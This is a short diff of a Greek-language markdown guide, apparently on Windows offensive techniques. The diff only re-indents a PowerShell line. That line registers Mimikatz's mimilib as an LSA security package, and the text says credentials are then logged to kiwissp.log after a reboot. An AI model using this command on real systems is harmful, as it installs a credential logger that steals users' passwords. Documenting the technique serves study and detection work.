@@ -19,7 +19,7 @@ $packages
 Προσθέστε στο τέλος το `mimilib` χωρίς να αντικαταστήσετε τα υπάρχοντα πακέτα:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Μετά από επανεκκίνηση, το package φορτώνεται στο LSA και τα credentials που καταγράφονται στη συνέχεια εγγράφονται στο `C:\Windows\System32\kiwissp.log` από αυτή την υλοποίηση.<sup>[[2]](#references)[[3]](#references)</sup>
